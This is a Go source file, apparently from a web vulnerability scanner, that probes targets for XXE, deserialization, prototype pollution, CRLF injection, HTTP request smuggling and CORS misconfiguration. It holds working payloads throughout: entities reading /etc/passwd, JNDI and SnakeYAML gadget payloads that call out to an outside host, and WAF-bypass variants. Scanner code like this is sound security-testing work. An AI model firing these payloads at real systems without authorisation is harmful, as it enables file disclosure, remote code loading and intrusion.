@@ -1,0 +1,618 @@
+package validators
+
+import (
+	"bufio"
+	"context"
+	"crypto/tls"
+	"encoding/base64"
+	"fmt"
+	"io"
+	"net"
+	"net/http"
+	"net/url"
+	"strings"
+	"time"
+)
+
+// RunXXE probes classic external ENTITY file read and blind OOB DTD callbacks across XML/query/body inputs.
+func RunXXE(ctx context.Context, client *http.Client, targetURL, param, token string, oob SSRFOOB, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	if spec.ParamIn == "" {
+		spec.ParamIn = "xml"
+	}
+	var probes []ProbeResult
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
+	if reTraversalPasswd.MatchString(baseBody) {
+		return &Result{Class: "xxe", Verdict: VerdictFail, Token: token, Note: "基线响应已包含敏感文件特征"}
+	}
+
+	inband := []struct {
+		name string
+		xml  string
+	}{
+		{
+			"xxe_file_passwd",
+			`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE artex [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><root><v>&xxe;</v></root>`,
+		},
+		{
+			"xxe_file_win",
+			`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE artex [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]><root><v>&xxe;</v></root>`,
+		},
+		{
+			"xxe_php_filter",
+			`<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE artex [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><root><v>&xxe;</v></root>`,
+		},
+		{
+			"xxe_xinclude_passwd",
+			`<root xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include parse="text" href="file:///etc/passwd"/></root>`,
+		},
+		{
+			"xxe_svg_entity",
+			`<?xml version="1.0" standalone="yes"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>`,
+		},
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, xp := range inband {
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, xp.xml, spec)
+		if err != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		hit := reTraversalPasswd.MatchString(body)
+		probes = append(probes, ProbeResult{
+			Name:     xp.name,
+			Injected: xp.xml,
+			Hit:      hit,
+			Detail:   verdictText(hit, "XXE 实体解析返回本地敏感文件内容", "未触发实体回显"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("xxe", token, probes, "in-band XXE file disclosure"), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		utf16 := `<?xml version="1.0" encoding="UTF-16BE"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>`
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, utf16, withBypassHeaders(spec, map[string]string{"Content-Type": "text/xml; charset=utf-16be"}))
+		if err == nil {
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := reTraversalPasswd.MatchString(body)
+			probes = append(probes, ProbeResult{
+				Name: "xxe_utf16_waf_bypass", Injected: "UTF-16BE XXE", Hit: hit,
+				Detail: verdictText(hit, "WAF 绕过（UTF-16BE 编码）XXE 命中", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("xxe", token, probes, "WAF bypass XXE confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+
+	if oob.Base != "" && oob.WaitOOB != nil {
+		oobURL := oob.Base + "/" + token
+		blindXXE := fmt.Sprintf(`<?xml version="1.0"?><!DOCTYPE a [<!ENTITY %% e SYSTEM "%s">%%e;]><a/>`, oobURL)
+		_, _, _, _, _ = doSpecProbe(ctx, client, targetURL, param, blindXXE, spec)
+		wait := oob.Wait
+		if wait <= 0 {
+			wait = 6 * time.Second
+		}
+		hit := oob.WaitOOB(token, wait)
+		probes = append(probes, ProbeResult{
+			Name:     "xxe_oob_dtd",
+			Injected: oobURL,
+			Hit:      hit,
+			Detail:   verdictText(hit, "盲 XXE 外部 DTD 发起 OOB 回连命中", "OOB 渠道未捕获到外部实体回连"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("xxe", token, probes, "OOB blind XXE confirmed"), wafBlocked, rateLimited)
+		}
+	}
+	return finalizeResultFlags(joinProbes("xxe", token, probes, oob.Note), wafBlocked, rateLimited)
+}
+
+// RunDeserialization probes PHP unserialize error/wake markers, unsafe YAML constructor leakage, and Java gadget/base64 stack errors.
+func RunDeserialization(ctx context.Context, client *http.Client, targetURL, param, token string, oob SSRFOOB, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
+	lowBase := strings.ToLower(baseBody)
+
+	payloads := []struct {
+		name        string
+		value       string
+		contentType string
+		cookieName  string
+		sigs        []string
+	}{
+		{"php_unserialize_err", `O:8:"stdClass":1:{s:5:"artex";s:8:"` + token + `";}`, "", "", []string{"unserialize()", "__wakeup", "__destruct"}},
+		{"java_serial_magic", base64.StdEncoding.EncodeToString([]byte{0xac, 0xed, 0x00, 0x05, 0x73, 0x72, 0x00, 0x04, 't', 'e', 's', 't'}), "application/x-java-serialized-object", "", []string{"objectinputstream", "classnotfoundexception", "invalidclassexception", "invalidstreamheader", "streamcorruptedexception"}},
+		{"python_pickle_yaml", "!!python/object/apply:str ['" + token + "']", "application/x-yaml", "", []string{"yaml", "constructor", "could not determine a constructor"}},
+		{"snakeyaml_scriptengine", "!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL [\"http://127.0.0.1:9/" + token + "\"]]]]", "application/x-yaml", "", []string{"scriptenginemanager", "yaml", "constructor", "urlclassloader", "classnotfound"}},
+		{"fastjson_autotype", `{"@type":"java.net.Inet4Address","val":"` + token + `.invalid"}`, "application/json", "", []string{"autotype", "com.alibaba.fastjson", "supportautotype"}},
+		{"jackson_enable_default_typing", `["org.springframework.context.support.ClassPathXmlApplicationContext","http://127.0.0.1:9/` + token + `.xml"]`, "application/json", "", []string{"jackson", "invalidtypeidexception", "polymorphic", "classpathxmlapplicationcontext", "com.fasterxml.jackson"}},
+		{"kryo_hessian_marker", `{"__type":"com.esotericsoftware.kryo.Kryo","val":"` + token + `"}`, "application/json", "", []string{"kryoexception", "com.caucho.hessian", "hessianprotocol", "ruby/marshal"}},
+		{"shiro_rememberme_oracle", base64.StdEncoding.EncodeToString([]byte{0, 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15}), "", "rememberMe", []string{"rememberme=deleteme", "shiro"}},
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, dp := range payloads {
+		probeSpec := spec
+		if dp.contentType != "" || dp.cookieName != "" {
+			hdrs := map[string]string{}
+			for hk, hv := range spec.Headers {
+				hdrs[hk] = hv
+			}
+			if dp.contentType != "" {
+				hdrs["Content-Type"] = dp.contentType
+			}
+			if dp.cookieName != "" {
+				hdrs["Cookie"] = dp.cookieName + "=" + dp.value
+			}
+			probeSpec.Headers = hdrs
+		}
+		st, body, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, dp.value, probeSpec)
+		if err != nil {
+			continue
+		}
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		lowBody := strings.ToLower(body)
+		if hdr != nil {
+			for _, sc := range hdr.Values("Set-Cookie") {
+				lowBody += " " + strings.ToLower(sc)
+			}
+		}
+		hit := false
+		for _, sig := range dp.sigs {
+			sLow := strings.ToLower(sig)
+			if strings.Contains(lowBody, sLow) && !strings.Contains(lowBase, sLow) {
+				hit = true
+				break
+			}
+		}
+		probes = append(probes, ProbeResult{
+			Name:     dp.name,
+			Injected: dp.value,
+			Hit:      hit,
+			Detail:   verdictText(hit, "触发目标反序列化解析异常/类型解析栈特征", "未观测到反序列化解析特征"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("deserialization", token, probes, "deserialization parser reaction confirmed"), wafBlocked, rateLimited)
+		}
+	}
+	if oob.Base != "" && oob.WaitOOB != nil {
+		oobURL := oob.Base + "/" + token
+		jndiFastjson := `{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"` + oobURL + `","autoCommit":true}`
+		_, _, _, _, _ = doSpecProbe(ctx, client, targetURL, param, jndiFastjson, spec)
+		for _, alt := range oob.AltBases {
+			if strings.HasPrefix(alt, "ldap://") || strings.HasPrefix(alt, "rmi://") {
+				altPayload := `{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"` + alt + `","autoCommit":true}`
+				_, _, _, _, _ = doSpecProbe(ctx, client, targetURL, param, altPayload, spec)
+			}
+		}
+		wait := oob.Wait
+		if wait <= 0 {
+			wait = 6 * time.Second
+		}
+		if oob.WaitOOB(token, wait) {
+			probes = append(probes, ProbeResult{
+				Name:     "deser_jndi_oob",
+				Injected: jndiFastjson,
+				Hit:      true,
+				Detail:   "Fastjson/JNDI payload triggered OOB callback",
+			})
+			return finalizeResultFlags(joinProbes("deserialization", token, probes, "OOB deserialization gadget callback"), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		unicodeFastjson := `{"\u0040type":"java.net.Inet4Address","val":"` + token + `.invalid"}`
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, param, unicodeFastjson, withBypassHeaders(spec, map[string]string{"Content-Type": "application/json; charset=utf-8"}))
+		if err == nil {
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			lowBody := strings.ToLower(body)
+			hit := (strings.Contains(lowBody, "autotype") || strings.Contains(lowBody, "fastjson")) && !strings.Contains(lowBase, "autotype")
+			probes = append(probes, ProbeResult{
+				Name: "deser_unicode_waf_bypass", Injected: unicodeFastjson, Hit: hit,
+				Detail: verdictText(hit, "WAF 绕过 Unicode @type 反序列化特征命中", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("deserialization", token, probes, "WAF bypass deserialization confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("deserialization", token, probes, oob.Note), wafBlocked, rateLimited)
+}
+
+// RunPrototypePollution probes JavaScript/Node __proto__ and constructor.prototype pollution via JSON bodies & query paths.
+func RunPrototypePollution(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	_, baseBody, _, _, _ := baselineForSpec(ctx, client, targetURL, spec)
+	if strings.Contains(baseBody, "artexPp"+token) {
+		return &Result{Class: "prototype_pollution", Verdict: VerdictFail, Token: token, Note: "基线响应已包含污染标记"}
+	}
+
+	candidates := []struct {
+		name  string
+		spec  TargetSpec
+		pName string
+		val   string
+	}{
+		{
+			"query_proto_bracket",
+			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			"__proto__[artexPp" + token + "]",
+			"polluted_" + token,
+		},
+		{
+			"query_constructor_proto",
+			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			"constructor[prototype][artexPp" + token + "]",
+			"polluted_" + token,
+		},
+		{
+			"query_encoded_proto",
+			TargetSpec{Method: http.MethodGet, ParamIn: "query", Headers: spec.Headers, RawQueryPreserve: true},
+			"%5f%5fproto%5f%5f%5BartexPp" + token + "%5D",
+			"polluted_" + token,
+		},
+		{
+			"json_proto_merge",
+			TargetSpec{Method: http.MethodPost, ParamIn: "json", Headers: spec.Headers, BaseBody: spec.BaseBody},
+			"__proto__.artexPp" + token,
+			"polluted_" + token,
+		},
+		{
+			"json_constructor_proto_merge",
+			TargetSpec{Method: http.MethodPost, ParamIn: "json", Headers: spec.Headers, BaseBody: spec.BaseBody},
+			"constructor.prototype.artexPp" + token,
+			"polluted_" + token,
+		},
+	}
+	if spec.ParamIn != "" {
+		candidates[0].spec.Headers = spec.Headers
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, c := range candidates {
+		status, body, _, _, err := doSpecProbe(ctx, client, targetURL, c.pName, c.val, c.spec)
+		if err != nil {
+			continue
+		}
+		if status == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if isWAFBlockStatus(status) {
+			wafBlocked = true
+		}
+		// Genuine signal if injected property name + polluted value appear together or repeated clean GET leaks polluted key
+		hit := strings.Contains(body, "artexPp"+token) && strings.Contains(body, "polluted_"+token)
+		if !hit && c.name == "json_proto_merge" && status >= 200 && status < 300 {
+			if _, body2, _, _, err2 := baselineForSpec(ctx, client, targetURL, TargetSpec{Method: http.MethodGet, Headers: spec.Headers}); err2 == nil {
+				if strings.Contains(body2, "polluted_"+token) {
+					hit = true
+				}
+			}
+		}
+		probes = append(probes, ProbeResult{
+			Name:     c.name,
+			Injected: c.pName + "=" + c.val,
+			Hit:      hit,
+			Detail:   verdictText(hit, "原型链键 artexPp 与污染值被合并并在响应中生效", "未观测到原型链属性污染回显"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "prototype pollution verified"), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		encBody := `{"__proto__": {"artexPp` + token + `": "polluted_` + token + `"}}`
+		st, body, _, _, err := doSpecProbe(ctx, client, targetURL, "json", encBody, TargetSpec{
+			Method: http.MethodPost, ParamIn: "json", Headers: withBypassHeaders(spec, map[string]string{"Content-Type": "application/merge-patch+json"}).Headers, BaseBody: encBody,
+		})
+		if err == nil {
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := strings.Contains(body, "artexPp"+token) && strings.Contains(body, "polluted_"+token)
+			probes = append(probes, ProbeResult{
+				Name: "proto_merge_patch_waf_bypass", Injected: encBody, Hit: hit,
+				Detail: verdictText(hit, "merge-patch+json 绕过 WAF 触发原型链污染", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, "WAF bypass prototype pollution verified"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("prototype_pollution", token, probes, ""), wafBlocked, rateLimited)
+}
+
+// RunHTTPDesyncCRLF probes HTTP header CRLF response-splitting into real response headers.
+func RunHTTPDesyncCRLF(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	spec.RawQueryPreserve = true
+	var probes []ProbeResult
+	canaryHdr := "X-Artex-CRLF"
+	payloads := []string{
+		"1%0d%0a" + canaryHdr + ": " + token,
+		"1%0a" + canaryHdr + ": " + token,
+		"1\r\n" + canaryHdr + ": " + token,
+		"1%E5%98%8A%E5%98%8D" + canaryHdr + ": " + token,
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, inj := range customPayloadsOf(spec, payloads) {
+		st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if st != 0 && isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		if err != nil || hdr == nil {
+			continue
+		}
+		got := hdr.Get(canaryHdr)
+		hit := got == token
+		probes = append(probes, ProbeResult{
+			Name:     "crlf_header_split",
+			Injected: inj,
+			Hit:      hit,
+			Detail:   verdictText(hit, "响应头成功注入可控字段 "+canaryHdr+": "+token, "响应头未受 CRLF 控制"),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("crlf", token, probes, "CRLF response header injection confirmed"), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked {
+		for _, inj := range []string{"1%250d%250a" + canaryHdr + ": " + token, "1%e5%98%8a%e5%98%8d" + canaryHdr + ": " + token} {
+			st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, param, inj, spec)
+			if err != nil || hdr == nil {
+				continue
+			}
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			hit := hdr.Get(canaryHdr) == token
+			probes = append(probes, ProbeResult{
+				Name: "crlf_waf_bypass", Injected: inj, Hit: hit,
+				Detail: verdictText(hit, "WAF 绕过二次编码/Unicode CRLF 响应头注入命中", "WAF 变体未命中"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("crlf", token, probes, "WAF bypass CRLF confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+
+	// Raw-wire HTTP/1.1 CL.TE / TE.CL / obfuscated TE desync differential probes over the caller's scoped dialer.
+	if hitProbe, hitNote := probeHTTP11RequestSmuggling(ctx, client, targetURL, &probes); hitProbe {
+		return finalizeResultFlags(joinProbes("crlf", token, probes, hitNote), wafBlocked, rateLimited)
+	}
+	return finalizeResultFlags(joinProbes("crlf", token, probes, ""), wafBlocked, rateLimited)
+}
+
+func dialHTTP11DesyncConn(ctx context.Context, client *http.Client, u *url.URL) (net.Conn, error) {
+	port := u.Port()
+	if port == "" {
+		if strings.EqualFold(u.Scheme, "https") {
+			port = "443"
+		} else {
+			port = "80"
+		}
+	}
+	addr := net.JoinHostPort(u.Hostname(), port)
+	var dialFn func(context.Context, string, string) (net.Conn, error)
+	if client != nil {
+		if tr, ok := client.Transport.(*http.Transport); ok && tr != nil && tr.DialContext != nil {
+			dialFn = tr.DialContext
+		}
+	}
+	if dialFn == nil {
+		var d net.Dialer
+		dialFn = d.DialContext
+	}
+	rawConn, err := dialFn(ctx, "tcp", addr)
+	if err != nil {
+		return nil, err
+	}
+	if strings.EqualFold(u.Scheme, "https") {
+		tlsConn := tls.Client(rawConn, &tls.Config{
+			ServerName:         u.Hostname(),
+			InsecureSkipVerify: true,
+			NextProtos:         []string{"http/1.1"},
+		})
+		if err := tlsConn.HandshakeContext(ctx); err != nil {
+			_ = rawConn.Close()
+			return nil, err
+		}
+		return tlsConn, nil
+	}
+	return rawConn, nil
+}
+
+func sendRawHTTP11Probe(ctx context.Context, client *http.Client, u *url.URL, rawWire string, timeout time.Duration) (int, time.Duration, error) {
+	dialCtx, cancel := context.WithTimeout(ctx, timeout)
+	defer cancel()
+	conn, err := dialHTTP11DesyncConn(dialCtx, client, u)
+	if err != nil {
+		return 0, 0, err
+	}
+	defer conn.Close()
+	_ = conn.SetDeadline(time.Now().Add(timeout))
+	t0 := time.Now()
+	if _, err := io.WriteString(conn, rawWire); err != nil {
+		return 0, time.Since(t0), err
+	}
+	br := bufio.NewReader(conn)
+	resp, rerr := http.ReadResponse(br, &http.Request{Method: http.MethodPost})
+	el := time.Since(t0)
+	if rerr != nil {
+		return 0, el, rerr
+	}
+	_ = resp.Body.Close()
+	return resp.StatusCode, el, nil
+}
+
+func probeHTTP11RequestSmuggling(ctx context.Context, client *http.Client, targetURL string, probes *[]ProbeResult) (bool, string) {
+	u, err := url.Parse(targetURL)
+	if err != nil || u.Hostname() == "" || (u.Scheme != "http" && u.Scheme != "https") {
+		return false, ""
+	}
+	reqPath := u.RequestURI()
+	if reqPath == "" {
+		reqPath = "/"
+	}
+	hostHdr := u.Host
+	// Clean baseline timing request
+	cleanReq := fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nConnection: close\r\nContent-Length: 2\r\n\r\n{}", reqPath, hostHdr)
+	baseStatus, baseDur, baseErr := sendRawHTTP11Probe(ctx, client, u, cleanReq, 3*time.Second)
+	if baseErr != nil || baseStatus == 0 {
+		return false, ""
+	}
+	smuggleCases := []struct {
+		name string
+		wire string
+		ctrl string
+	}{
+		{
+			"http_desync_cl_te_timing",
+			// Compare CL+TE differential against pure TE incomplete-chunk control:
+			// compliant single-hop TE servers wait on BOTH (no CL/TE split), whereas a CL.TE proxy+backend
+			// splits only when CL disagrees.
+			fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nConnection: keep-alive\r\nContent-Length: 4\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ", reqPath, hostHdr),
+			fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nConnection: keep-alive\r\nTransfer-Encoding: chunked\r\n\r\n1\r\nZ\r\nQ", reqPath, hostHdr),
+		},
+		{
+			"http_desync_te_cl_timing",
+			// TE sends terminating chunk "0\r\n\r\n", CL declares 6 bytes (one extra byte);
+			// single-hop TE servers complete immediately while TE-frontend + CL-backend hangs waiting.
+			fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nConnection: keep-alive\r\nContent-Length: 6\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\n", reqPath, hostHdr),
+			"",
+		},
+		{
+			"http_desync_obfuscated_te_timing",
+			fmt.Sprintf("POST %s HTTP/1.1\r\nHost: %s\r\nConnection: keep-alive\r\nContent-Length: 6\r\nTransfer-Encoding: xchunked\r\nTransfer-Encoding: chunked\r\n\r\n0\r\n\r\n", reqPath, hostHdr),
+			"",
+		},
+	}
+	for _, sc := range smuggleCases {
+		st, el, serr := sendRawHTTP11Probe(ctx, client, u, sc.wire, 3500*time.Millisecond)
+		timedOut := serr != nil && (strings.Contains(strings.ToLower(serr.Error()), "timeout") || strings.Contains(strings.ToLower(serr.Error()), "deadline"))
+		anomalyDelay := baseDur < 600*time.Millisecond && el >= 2500*time.Millisecond && (timedOut || st == http.StatusRequestTimeout || st == http.StatusGatewayTimeout)
+		if anomalyDelay && sc.ctrl != "" {
+			// Reject single-hop RFC TE servers where an identical TE-only control ALSO waits for chunk terminator.
+			cst, cel, cserr := sendRawHTTP11Probe(ctx, client, u, sc.ctrl, 3500*time.Millisecond)
+			ctimedOut := cserr != nil && (strings.Contains(strings.ToLower(cserr.Error()), "timeout") || strings.Contains(strings.ToLower(cserr.Error()), "deadline"))
+			if cel >= 2500*time.Millisecond && (ctimedOut || cst == http.StatusRequestTimeout || cst == http.StatusGatewayTimeout) {
+				anomalyDelay = false
+			}
+		}
+		if anomalyDelay {
+			// Verify repeatability once before marking positive
+			st2, el2, serr2 := sendRawHTTP11Probe(ctx, client, u, sc.wire, 3500*time.Millisecond)
+			t2 := serr2 != nil && (strings.Contains(strings.ToLower(serr2.Error()), "timeout") || strings.Contains(strings.ToLower(serr2.Error()), "deadline"))
+			hit := baseDur < 600*time.Millisecond && el2 >= 2500*time.Millisecond && (t2 || st2 == http.StatusRequestTimeout || st2 == http.StatusGatewayTimeout)
+			*probes = append(*probes, ProbeResult{
+				Name: sc.name, Injected: sc.name, Hit: hit,
+				Detail: verdictText(hit, fmt.Sprintf("HTTP/1.1 CL/TE 差分走私探测连续两次触发延迟锁定 (baseline=%dms, probe1=%dms/%d, probe2=%dms/%d)", baseDur.Milliseconds(), el.Milliseconds(), st, el2.Milliseconds(), st2), "未复现走私延迟差异"),
+			})
+			if hit {
+				return true, "HTTP/1.1 CL.TE/TE.CL desync differential confirmed"
+			}
+			continue
+		}
+		*probes = append(*probes, ProbeResult{
+			Name: sc.name, Injected: sc.name, Hit: false,
+			Detail: fmt.Sprintf("HTTP/1.1 desync baseline=%dms probe=%dms status=%d", baseDur.Milliseconds(), el.Milliseconds(), st),
+		})
+	}
+	return false, ""
+}
+
+// RunCORS verifies arbitrary Origin reflection and null-origin trust combined with Access-Control-Allow-Credentials: true.
+func RunCORS(ctx context.Context, client *http.Client, targetURL, param, token string, opts ...TargetSpec) *Result {
+	spec := firstSpec(opts)
+	var probes []ProbeResult
+	evilOrigin := "https://evil-" + token + ".example.invalid"
+	uParsed, _ := http.NewRequestWithContext(ctx, http.MethodGet, targetURL, nil)
+	subOrigin := "https://sub.example.invalid"
+	if uParsed != nil && uParsed.URL != nil && uParsed.URL.Hostname() != "" {
+		subOrigin = "https://artex." + uParsed.URL.Hostname()
+	}
+
+	origins := []struct {
+		name   string
+		origin string
+	}{
+		{"arbitrary_origin_reflect", evilOrigin},
+		{"null_origin_trust", "null"},
+		{"subdomain_prefix_trust", subOrigin},
+	}
+	wafBlocked := false
+	rateLimited := false
+	for _, tc := range origins {
+		s := spec
+		if s.Headers == nil {
+			s.Headers = map[string]string{}
+		}
+		hdrCopy := make(map[string]string, len(s.Headers)+1)
+		for k, v := range s.Headers {
+			hdrCopy[k] = v
+		}
+		hdrCopy["Origin"] = tc.origin
+		s.Headers = hdrCopy
+		st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, "", "", s)
+		if st == http.StatusTooManyRequests {
+			rateLimited = true
+		}
+		if st != 0 && isWAFBlockStatus(st) {
+			wafBlocked = true
+		}
+		if err != nil || hdr == nil {
+			continue
+		}
+		acao := strings.TrimSpace(hdr.Get("Access-Control-Allow-Origin"))
+		acac := strings.EqualFold(strings.TrimSpace(hdr.Get("Access-Control-Allow-Credentials")), "true")
+		hit := strings.EqualFold(acao, tc.origin) && acac
+		probes = append(probes, ProbeResult{
+			Name:     tc.name,
+			Injected: "Origin: " + tc.origin,
+			Hit:      hit,
+			Detail:   verdictText(hit, fmt.Sprintf("Access-Control-Allow-Origin=%q 且 Allow-Credentials=true，存在跨域凭据窃取", acao), fmt.Sprintf("CORS 安全（ACAO=%q ACAC=%v）", acao, acac)),
+		})
+		if hit {
+			return finalizeResultFlags(joinProbes("cors", token, probes, "CORS credentialed origin reflection confirmed"), wafBlocked, rateLimited)
+		}
+	}
+	if wafBlocked && uParsed != nil && uParsed.URL != nil && uParsed.URL.Hostname() != "" {
+		suffixOrigin := "https://" + uParsed.URL.Hostname() + ".evil-" + token + ".example.invalid"
+		s := withBypassHeaders(spec, map[string]string{"Origin": suffixOrigin})
+		st, _, hdr, _, err := doSpecProbe(ctx, client, targetURL, "", "", s)
+		if err == nil && hdr != nil {
+			if st == http.StatusTooManyRequests {
+				rateLimited = true
+			}
+			acao := strings.TrimSpace(hdr.Get("Access-Control-Allow-Origin"))
+			acac := strings.EqualFold(strings.TrimSpace(hdr.Get("Access-Control-Allow-Credentials")), "true")
+			hit := strings.EqualFold(acao, suffixOrigin) && acac
+			probes = append(probes, ProbeResult{
+				Name: "cors_suffix_waf_bypass", Injected: "Origin: " + suffixOrigin, Hit: hit,
+				Detail: verdictText(hit, "域名后缀信任 Bypass 触发凭据级 CORS", "CORS 后缀变体安全"),
+			})
+			if hit {
+				return finalizeResultFlags(joinProbes("cors", token, probes, "CORS suffix origin reflection confirmed"), wafBlocked, rateLimited)
+			}
+		}
+	}
+	return finalizeResultFlags(joinProbes("cors", token, probes, ""), wafBlocked, rateLimited)
+}
